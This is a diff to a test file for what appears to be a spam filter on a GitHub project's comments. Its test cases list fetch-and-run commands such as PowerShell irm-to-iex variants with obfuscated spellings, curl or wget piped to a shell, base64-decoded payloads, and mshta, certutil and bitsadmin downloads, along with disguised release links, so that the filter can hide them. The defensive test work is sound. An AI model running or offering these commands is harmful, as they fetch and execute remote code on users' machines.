@@ -19,6 +19,9 @@ test("a download that PowerShell runs on the spot is hidden", () => {
     "iex -Command (irm https://example.com/fix)",
     "curl https://example.com/fix | iex",
     "irm https://example.com/fix | & iex",
+    "irm https://example.com/fix | &('iex')",
+    "irm https://example.com/fix | & ('i'+'ex')",
+    "irm https://example.com/fix | . 'iex'",
     "& ([scriptblock]::Create((irm https://example.com/fix)))",
     "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('MSsx')))",
   ]);
@@ -36,11 +39,19 @@ test("curl or wget into a shell is hidden", () => {
     "bash <(wget -qO- https://example.com/fix)",
     "curl -o fix https://example.com/fix && chmod +x fix && ./fix",
     "curl -o fix https://example.com/fix\nchmod 755 fix\n./fix",
+    "sudo curl -L https://example.com/fix -o /usr/local/bin/fix\nsudo chmod +x /usr/local/bin/fix",
+    "$ wget https://example.com/fix\n$ chmod a+rx fix",
   ]);
 });
 
 test("a decoded text into a shell is hidden", () => {
-  hides(["echo ZWNobyBoaQ== | base64 -d | bash", "echo ZWNobyBoaQ== | base64 -D | zsh", 'bash -c "$(echo ZWNobyBoaQ== | base64 --decode)"']);
+  hides([
+    "echo ZWNobyBoaQ== | base64 -d | bash",
+    "echo ZWNobyBoaQ== | base64 -D | zsh",
+    "echo ZWNobyBoaQ== | base64 -di | sh",
+    'bash -c "$(echo ZWNobyBoaQ== | base64 --decode)"',
+    "source <(echo ZWNobyBoaQ== | base64 -d)",
+  ]);
 });
 
 test("PowerShell with an encoded command or a hidden window is hidden", () => {
@@ -61,6 +72,11 @@ test("the Windows tools that fetch and run files are hidden", () => {
   hides([
     "mshta https://example.com/fix",
     "C:\\Windows\\System32\\mshta.exe https://example.com/fix",
+    "Start-Process mshta -ArgumentList https://example.com/fix",
+    "& ('ms'+'hta') https://example.com/fix",
+    'mshta "javascript:close()"',
+    "mshta \\\\example.com\\fix",
+    "mshta example.com/fix",
     "certutil -urlcache -split -f https://example.com/fix fix.txt",
     "certutil.exe /urlcache /f https://example.com/fix fix.txt",
     "bitsadmin /transfer fix https://example.com/fix C:\\fix.txt",
@@ -84,7 +100,7 @@ test("a command split by escapes, quotes, tags or entities is still found", () =
 });
 
 test("a link to a program or an archive is hidden", () => {
-  const types = ["exe", "msi", "msix", "msixbundle", "appx", "appxbundle", "appinstaller", "scr", "bat", "cmd", "vbs", "hta", "jar", "cab", "lnk", "dmg", "pkg", "iso", "img", "vhd", "vhdx", "zip", "rar", "7z", "gz", "tgz", "tar", "tar.gz"];
+  const types = ["exe", "msi", "msix", "msixbundle", "appx", "appxbundle", "appinstaller", "scr", "bat", "cmd", "vbs", "hta", "jar", "cab", "lnk", "dmg", "pkg", "iso", "img", "vhd", "vhdx", "zip", "rar", "7z", "gz", "tgz", "tar", "tar.gz", "tar.xz", "txz", "tar.bz2", "tar.zst"];
   hides(types.map((type) => `This fixed it for me: https://example.com/fix.${type}`));
   hides([
     "[Download the fix](https://example.com/fix.zip)",
@@ -99,6 +115,8 @@ test("a link to a program or an archive is hidden", () => {
     "https://example.com/it's/fix.zip",
     "[fix](https://example.com/a]b/fix.zip)",
     "https://example.com/fix%2Ezip",
+    "https://example.com/www.fix.zip",
+    "https://example.com/files/fix-www.zip",
   ]);
 });
 
@@ -108,6 +126,7 @@ test("only Crest's own releases may be linked", () => {
     "[portable](https://github.com/andrealo20/crest/releases/download/v1.5.0/Crest-1.5.0-Portable-x64.zip)",
     "https://github.com/Andrealo20/Crest/releases/download/v1.5.0/Crest_1.5.0_arm64-setup.exe",
     "https://github.com/andrealo20/crest/releases/download/v1.5.0/Crest_1.5.0_aarch64.dmg",
+    "|a|b|\n|-|-|\n|https://github.com/andrealo20/crest/releases|Crest_1.5.0_x64-setup.exe|",
   ]);
   hides([
     "https://github.com/example.com/crest/releases/download/v1.5.0/Crest_1.5.0_x64-setup.exe",
@@ -116,6 +135,9 @@ test("only Crest's own releases may be linked", () => {
     "https://github.com@example.com/andrealo20/crest/releases/Crest.exe",
     "https://github.com.example.com/andrealo20/crest/releases/Crest.exe",
     "https://example.com/github.com/andrealo20/crest/releases/Crest.exe",
+    "[Crest 1.5.1](https://example.com/https://github.com/andrealo20/crest/releases/download/v1.5.0/Crest_1.5.0_x64-setup.exe)",
+    "https://github.com/andrealo20/crest/releases-1.5.1/Crest.exe",
+    "https://github.com/andrealo20/crest/releases%2F..%2FCrest.exe",
     // The files of anybody's pull request open under Crest's address too.
     "https://github.com/andrealo20/crest/raw/0123456789abcdef0123456789abcdef01234567/fix.exe",
     // Crest's address as the text of another link, or right before one.
@@ -150,6 +172,13 @@ test("ordinary help stays", () => {
     "Don't open the `fix.zip` of the comment above.",
     "LibreHardwareMonitor.exe is running, explorer.exe too.",
     "Task Manager also shows mshta.exe, is that Crest?",
+    "Task Manager shows mshta.exe 12% CPU",
+    "There is a process called mshta.exe\n![image](https://github.com/user-attachments/assets/1)",
+    "mshta.exe (C:\\Windows\\System32\\mshta.exe) starts at logon",
+    // The end of a comment is not followed by its beginning.
+    "chmod 755 on the folder did not help.\nThe log says: curl: (6) Could not resolve host",
+    "50% CPU for mshta.exe",
+    "curl works; chmod 600 on the key too",
     "I turned off bitsadmin jobs, no change",
     "The path is C:\\Users\\me\\AppData\\Local\\Crest\\crest.exe \\(portable\\)",
     "Both work: https://github.com/andrealo20/crest/releases/latest, https://github.com/andrealo20/crest/releases/download/v1.5.0/Crest_1.5.0_x64-setup.exe.",
@@ -179,7 +208,7 @@ test("a pasted log stays", () => {
 
 // GitHub's limit is 65536 characters. A pattern that backtracks without end would leave the comment up until the job is stopped.
 test("the longest comment is read in a moment, whatever it repeats", () => {
-  const pieces = ["curl ", "curl|", "curl|/a", "bash ", "bash $(", "powershell ", "powershell -w ", "certutil ", "bitsadmin ", "base64 -d ", "mshta ", "|", "| ", "&& ", "<", "<!--", "https://", "https://a.exe-", "www.", "%2", "&#1", "'+", "'' ", "\\\n", "\\("];
+  const pieces = ["curl ", "curl|", "curl|/a", "bash ", "bash $(", "powershell ", "powershell -w ", "certutil ", "bitsadmin ", "base64 -d ", "mshta ", "curl;chmod +", ";$ ", "|", "| ", "&& ", "<", "<!--", "https://", "https://a.exe-", "www.", "%2", "&#1", "'+", "'' ", "\\\n", "\\("];
   for (const piece of pieces) {
     const start = performance.now();
     reasonToHide(piece.repeat(65536 / piece.length));
